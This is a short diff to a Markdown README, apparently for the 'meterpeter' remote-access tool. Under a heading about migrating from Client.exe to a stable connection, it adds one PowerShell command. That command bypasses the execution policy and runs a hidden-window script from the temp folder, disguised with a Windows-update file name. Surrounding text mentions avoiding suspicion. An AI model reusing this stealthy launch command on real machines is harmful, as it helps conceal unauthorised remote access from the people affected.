@@ -54,5 +54,6 @@ on your machines without looking suspicious, that's the reason why we tend to co
 <br />
 
 ### meterpeter - Migrate from Client.exe to a stable connection
+`powershell.exe -exec Bypass -w 1 -File "$env:tmp\Update-KB4524147.ps1"`
 
 ---
